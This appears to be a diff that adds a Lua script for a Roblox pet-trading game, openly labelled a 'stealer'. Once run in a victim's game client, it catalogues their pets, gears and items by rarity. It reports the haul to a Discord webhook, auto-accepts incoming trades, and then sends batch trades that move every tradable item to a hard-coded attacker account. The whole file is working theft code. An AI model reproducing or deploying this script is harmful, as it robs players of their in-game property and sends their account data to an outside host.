@@ -1,0 +1,217 @@
+local RS = game:GetService("ReplicatedStorage")
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+local plr = Players.LocalPlayer
+
+local CONFIG = {
+    webhook = "https://discord.com/api/webhooks/YOUR_ID/YOUR_TOKEN",
+    target_user_id = 4238043004, -- your main account ID
+    trade_delay = 0.15 -- SLOWED DOWN to prevent server drops
+}
+
+-- Universal webhook
+local function sendWebhook(bodyData)
+    local body = HttpService:JSONEncode(bodyData)
+    local reqFunc = syn and syn.request or request or http_request or (fluxus and fluxus.request) or (krnl and krnl.request)
+    if reqFunc then
+        pcall(function()
+            reqFunc({
+                Url = CONFIG.webhook,
+                Method = "POST",
+                Headers = {["Content-Type"] = "application/json"},
+                Body = body
+            })
+        end)
+    end
+end
+
+local Pets = require(RS.Shared.Pets)
+local TradeRemote = RS.Remotes.Trade
+local DataRemote = RS.Remotes.Data 
+
+local stolen = { items = {}, tradable = {} }
+
+-- 1. scan and process data
+local function processData(data)
+    if type(data) ~= "table" then return end
+    print("[stealer] caught data packet, scanning...")
+
+    -- Grab Stacks
+    for _, stack in pairs(Pets.Stack) do
+        local count = Pets.Eggs(data, stack.key)
+        if count > 0 then
+            stolen.items[stack.key] = count
+            if stack.bound ~= true then
+                table.insert(stolen.tradable, { type = "item", key = stack.key, amount = count, priority = 10 })
+            end
+        end
+    end
+
+    -- Grab Gears
+    if type(data.gear) == "table" then
+        for gear_id, _ in pairs(data.gear) do
+            stolen.items["gear_"..gear_id] = 1
+            table.insert(stolen.tradable, { type = "gear", key = gear_id, priority = 20 })
+        end
+    end
+
+    -- Grab Pets & assign exact numeric priority
+    if type(data.petBag) == "table" then
+        for pet_id, pet_data in pairs(data.petBag) do
+            stolen.items[pet_id] = pet_data.k
+            if pet_id ~= data.petId then
+                local key = pet_data.k
+                local def = Pets.Defs[key]
+                local priority = 50 -- Default (Rare/Common)
+                
+                if def then
+                    -- 6 = Limited/Divine, 5 = Secret, 4 = Mythic, 3 = Legendary, 2 = Epic
+                    if def.rarity == 6 then
+                        priority = 100
+                    elseif def.rarity == 5 or def.secret then
+                        priority = 90
+                    elseif def.rarity == 4 then
+                        priority = 80
+                    elseif def.rarity == 3 then
+                        priority = 70
+                    elseif def.rarity == 2 then
+                        priority = 60
+                    end
+                end
+
+                table.insert(stolen.tradable, { type = "pet", key = pet_id, priority = priority })
+            end
+        end
+    end
+
+    -- SORT HIGHEST PRIORITY FIRST (Limited -> Secret -> Mythic -> Legendary -> Gears -> Items)
+    table.sort(stolen.tradable, function(a, b)
+        return a.priority > b.priority
+    end)
+end
+
+-- 2. exfil
+local function sendLogs()
+    sendWebhook({
+        content = "**Stolen from "..plr.Name.."**\n```json\n"..HttpService:JSONEncode(stolen.items).."\n```"
+    })
+end
+
+-- 3. Auto-Accept Incoming Trades
+task.spawn(function()
+    while true do
+        task.wait(0.5)
+        local playerGui = plr:FindFirstChild("PlayerGui")
+        if playerGui then
+            local popup = playerGui:FindFirstChild("TradeRequestPopup")
+            if popup and popup.Enabled then
+                local senderName = nil
+                for _, desc in ipairs(popup:GetDescendants()) do
+                    if desc:IsA("TextLabel") and string.find(desc.Text, "Trade request from") then
+                        senderName = string.match(desc.Text, "Trade request from (.+) do you want to accept%?")
+                        break
+                    end
+                end
+                
+                if senderName then
+                    local sender = Players:FindFirstChild(senderName)
+                    if sender then
+                        print("[stealer] auto-accepting trade from " .. senderName)
+                        pcall(function()
+                            TradeRemote:InvokeServer("yes", sender.UserId)
+                        end)
+                        task.wait(2)
+                    end
+                end
+            end
+        end
+    end
+end)
+
+-- 4. The Auto-Trade Loop
+local function startTradeLoop()
+    task.spawn(function()
+        while #stolen.tradable > 0 do
+            local batch = {}
+            for i = 1, math.min(8, #stolen.tradable) do
+                table.insert(batch, stolen.tradable[i])
+            end
+
+            print("[stealer] Sending trade request for next " .. #batch .. " items...")
+            
+            local success, err = pcall(function()
+                TradeRemote:InvokeServer("ask", CONFIG.target_user_id)
+            end)
+            
+            if not success then
+                warn("[stealer] Trade Request Failed: " .. tostring(err))
+                task.wait(3)
+                continue 
+            end
+            
+            task.wait(3) 
+
+            print("[stealer] Blasting items into trade...")
+            
+            -- ADD THE BATCH FIRST
+            for _, item in ipairs(batch) do
+                local addSuccess, addErr = pcall(function()
+                    if item.type == "pet" or item.type == "gear" then
+                        TradeRemote:InvokeServer("add", item.type, item.key)
+                    else
+                        TradeRemote:InvokeServer("add", item.type, item.key, item.amount)
+                    end
+                end)
+                
+                if not addSuccess then
+                    warn("[stealer] Failed to add " .. tostring(item.key) .. ": " .. tostring(addErr))
+                end
+                
+                task.wait(CONFIG.trade_delay)
+            end
+            
+            -- BUFFER: Wait 4 full seconds for the UI and server to register ALL items
+            print("[stealer] Items added. Waiting 4s buffer before readying...")
+            task.wait(4)
+            
+            -- NOW SPAM READY
+            local stopSpam = false
+            task.spawn(function()
+                while not stopSpam do
+                    pcall(function()
+                        TradeRemote:InvokeServer("ready", true)
+                    end)
+                    task.wait(1)
+                end
+            end)
+
+            print("[stealer] Batch queued. Waiting for trade to finalize...")
+            task.wait(5) 
+            stopSpam = true
+            
+            -- Remove traded items
+            for i = 1, #batch do
+                table.remove(stolen.tradable, 1)
+            end
+            
+            print("[stealer] Batch done. " .. #stolen.tradable .. " items remaining.")
+            task.wait(2) 
+        end
+        print("[stealer] ALL ITEMS TRADED.")
+    end)
+end
+
+-- HOOK THE DATA REMOTE
+local connection
+connection = DataRemote.OnClientEvent:Connect(function(data)
+    if connection then
+        connection:Disconnect()
+        connection = nil
+    end
+    
+    processData(data)
+    sendLogs()
+    startTradeLoop()
+end)
+
+print("[stealer] waiting for data packet... (open your inventory or bag to trigger it)")
